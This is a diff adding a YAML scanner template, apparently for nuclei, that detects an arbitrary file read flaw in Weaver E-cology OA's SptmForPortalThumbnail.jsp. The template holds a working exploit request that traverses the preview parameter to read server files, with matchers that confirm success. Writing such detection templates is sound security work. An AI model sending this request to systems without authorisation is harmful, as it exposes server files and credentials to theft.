@@ -1,0 +1,38 @@
+id: weaver-sptmforportalthumbnail-lfi
+name: OA E-Weaver SptmForPortalThumbnail - Arbitrary File Read
+author: SleepingBag945
+severity: high
+description: The controllable preview parameters of SptmForPortalThumbnail.jsp are not filtered and are directly spliced to the web root directory for file downloading.
+tags:
+- weaver
+- e-cology
+- oa
+- lfi
+- vuln
+- nuclei
+references:
+- http://124.223.89.192/archives/e-cology8-14
+- https://github.com/GREENHAT7/pxplan/blob/main/xray_pocs/yaml-poc-weaver-weaver_e_cology_oa-readfile-CT-479157.yml
+info:
+  cwe-id: CWE-22
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /portal/SptmForPortalThumbnail.jsp?preview=portal/SptmForPortalThumbnail.jsp
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - weaver.general.BaseBean
+    - getServletConfig
+  - type: word
+    part: header
+    words:
+    - image/png
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
